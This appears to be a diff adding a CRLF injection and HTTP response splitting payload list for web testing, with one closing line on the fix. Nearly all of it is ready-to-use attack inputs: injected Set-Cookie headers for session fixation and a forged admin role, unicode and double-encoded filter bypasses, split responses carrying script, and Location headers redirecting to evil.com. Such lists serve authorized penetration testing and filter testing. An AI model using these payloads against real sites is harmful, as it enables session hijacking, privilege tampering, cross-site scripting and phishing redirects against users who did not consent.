@@ -1,0 +1,29 @@
+# CRLF injection / HTTP response splitting. Inject into params reflected into response HEADERS
+# (e.g. Location, Set-Cookie) or into logs. %0d = CR, %0a = LF.
+
+## --- header injection (add your own header) ---
+%0d%0aX-Injected:%20true
+%0d%0aSet-Cookie:%20sessionid=attacker
+%0aSet-Cookie:%20role=admin
+%0d%0aLocation:%20https://evil.com
+
+## --- single %0a sometimes enough ---
+%0aX-Injected:%20true
+%E5%98%8A%E5%98%8DX-Injected:%20true     # unicode CRLF (bypasses some filters)
+
+## --- response splitting -> injected body (XSS via headers) ---
+%0d%0a%0d%0a<script>alert(1)</script>
+%0d%0aContent-Length:%200%0d%0a%0d%0aHTTP/1.1%20200%20OK%0d%0aContent-Type:%20text/html%0d%0a%0d%0a<script>alert(1)</script>
+
+## --- open redirect via CRLF Location ---
+/%0d%0aLocation:%20https://evil.com
+/%0d%0aLocation:https://evil.com
+
+## --- session fixation via injected Set-Cookie ---
+%0d%0aSet-Cookie:%20sessionid=1234;%20path=/
+
+## --- double encoding (server decodes twice) ---
+%250d%250aX-Injected:%2520true
+
+# Fix: never put raw user input into response headers; strip CR/LF; use framework
+# APIs that encode header values.
